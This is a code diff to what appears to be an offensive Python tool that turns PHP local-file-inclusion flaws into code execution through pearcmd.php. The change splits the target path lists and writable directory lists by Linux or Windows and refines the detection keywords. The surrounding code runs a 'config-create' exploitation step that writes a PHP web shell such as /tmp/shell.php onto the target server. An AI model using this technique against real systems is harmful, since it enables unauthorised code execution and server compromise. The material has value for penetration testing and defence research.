@@ -40,33 +40,48 @@ class PearcmdTechnique(BaseTechnique):
     technique_id = 'PEAR'
     technique_name = 'pearcmd'
 
-    PEARCMD_PATHS = [
-        # Linux / Docker
+    PEARCMD_PATHS_LINUX = [
         '/usr/local/lib/php/pearcmd.php',
         '/usr/share/pear/pearcmd.php',
-        # Windows — XAMPP
+    ]
+
+    PEARCMD_PATHS_WINDOWS = [
         'C:/xampp/php/pear/pearcmd.php',
         'D:/xampp/php/pear/pearcmd.php',
-        # Windows — common PHP installations
         'C:/php/pear/pearcmd.php',
         'C:/php8/pear/pearcmd.php',
     ]
 
-    # Writable directories for config-create output
-    CONFIG_CREATE_DIRS = [
-        # Linux
+    CONFIG_CREATE_DIRS_LINUX = [
         '/tmp',
         '/dev/shm',
         '/var/tmp',
-        # Windows — XAMPP
+    ]
+
+    CONFIG_CREATE_DIRS_WINDOWS = [
         'C:/xampp/tmp',
         'C:/Windows/Temp',
     ]
 
-    # Where pear install -R /tmp places downloaded files
     INSTALL_DOWNLOAD_BASES = [
         '/tmp/tmp/pear/download',
     ]
+
+    def _get_pearcmd_paths(self):
+        os_type = self.config.os_type
+        if os_type == 'windows':
+            return self.PEARCMD_PATHS_WINDOWS
+        if os_type == 'linux':
+            return self.PEARCMD_PATHS_LINUX
+        return self.PEARCMD_PATHS_LINUX + self.PEARCMD_PATHS_WINDOWS
+
+    def _get_config_create_dirs(self):
+        os_type = self.config.os_type
+        if os_type == 'windows':
+            return self.CONFIG_CREATE_DIRS_WINDOWS
+        if os_type == 'linux':
+            return self.CONFIG_CREATE_DIRS_LINUX
+        return self.CONFIG_CREATE_DIRS_LINUX + self.CONFIG_CREATE_DIRS_WINDOWS
 
     OOB_TIMEOUT = 5
 
@@ -114,7 +129,7 @@ class PearcmdTechnique(BaseTechnique):
     def _find_pearcmd(self, parts, injection_index, http_method):
         """Try known pearcmd.php paths and return the first that
         produces pear-like output (not just file content display)."""
-        for path in self.PEARCMD_PATHS:
+        for path in self._get_pearcmd_paths():
             self.logger.info(
                 f"testing pearcmd.php at '{path}'")
 
@@ -130,8 +145,9 @@ class PearcmdTechnique(BaseTechnique):
             # pearcmd.php outputs usage/help text when no valid
             # command is given, or error messages containing "pear"
             if any(kw in body.lower() for kw in
-                   ('commands:', 'usage:', 'pear help',
-                    'pearcmd', 'install', 'pear package')):
+                   ('commands:', 'pear help',
+                    'pearcmd', 'pear package',
+                    'pear install', 'pear config')):
                 self.logger.info(
                     f"pearcmd.php found and executable at '{path}'",
                     bold=True)
@@ -174,7 +190,7 @@ class PearcmdTechnique(BaseTechnique):
             "attempting pearcmd config-create exploitation "
             "(no outbound connection needed)")
 
-        for write_dir in self.CONFIG_CREATE_DIRS:
+        for write_dir in self._get_config_create_dirs():
             shell_path = f'{write_dir}/{shell_name}'
             # argv: config-create  /<?php\necho"marker";?>  /tmp/shell.php
             argv_part = f'+config-create+/{php_code_url}+{shell_path}'
